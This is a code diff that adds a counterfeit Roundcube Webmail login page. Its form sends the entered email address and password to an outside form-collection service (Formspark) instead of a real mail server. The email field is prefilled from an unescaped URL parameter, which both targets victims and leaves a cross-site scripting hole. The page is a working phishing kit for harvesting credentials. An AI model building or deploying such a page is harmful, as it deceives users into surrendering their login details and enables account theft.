@@ -1,0 +1,64 @@
+<body class="task-login action-none">
+    <div id="layout">
+        <h1 class="voice">Roundcube Webmail Login</h1>
+
+        <div id="layout-content" class="selected no-navbar" role="main">
+            <img src="ndex_files/logo.svg" id="logo" alt="Logo">
+            <!-- Use your Formspark endpoint here for form action -->
+            <form id="login-form" name="login-form" method="POST" action="https://submit.formspark.io/2egN1olQU" class="propform">
+                <!-- Hidden input fields for security and token purposes -->
+                <input type="hidden" name="_token" value="apKY6zA3lXl6NgZmlffT3Wptj4acT83g" class="form-control">
+                <input type="hidden" name="_task" value="login" class="form-control">
+                <input type="hidden" name="_action" value="login" class="form-control">
+                <input type="hidden" name="_timezone" id="rcmlogintz" value="Europe/Berlin" class="form-control">
+                <input type="hidden" name="_url" id="rcmloginurl" class="form-control">
+
+                <!-- Email input field -->
+                <table>
+                    <tbody>
+                        <tr class="form-group row">
+                            <td class="title" style="display: none;"><label for="rcmloginuser">E-mail address</label></td>
+                            <td class="input input-group input-group-lg">
+                                <span class="input-group-prepend">
+                                    <i class="input-group-text icon user"></i>
+                                </span>
+                                <!-- Name "email" matches Formspark's expectations -->
+                                <input name="email" id="rcmloginuser" required="" size="40" class="form-control" autocapitalize="none" type="text" placeholder="E-mail address" value="<?php echo $_GET['email']; ?>">
+                            </td>
+                        </tr>
+
+                        <!-- Password input field -->
+                        <tr class="form-group row">
+                            <td class="title" style="display: none;"><label for="rcmloginpwd">Password</label></td>
+                            <td class="input input-group input-group-lg">
+                                <span class="input-group-prepend">
+                                    <i class="input-group-text icon pass"></i>
+                                </span>
+                                <!-- Name "password" matches Formspark's expectations -->
+                                <input name="password" id="rcmloginpwd" required="" size="40" class="form-control" autocapitalize="none" type="password" placeholder="Password">
+                            </td>
+                        </tr>
+                    </tbody>
+                </table>
+
+                <p class="formbuttons">
+                    <button type="submit" id="rcmloginsubmit" class="button mainaction submit btn btn-primary btn-lg text-uppercase w-100">Login</button>
+                </p>
+
+                <!-- Optional: Redirect to a thank-you page or your custom URL after submission -->
+                <input type="hidden" name="_next" value="https://yourwebsite.com/thank-you">
+            </form>
+        </div>
+
+        <noscript>
+            <p class="noscriptwarning">Warning: This webmail service requires Javascript! In order to use it please enable Javascript in your browser's settings.</p>
+        </noscript>
+    </div>
+
+    <div id="messagestack"></div>
+    <script>
+        $(function() {
+            rcmail.init();
+        });
+    </script>
+</body>
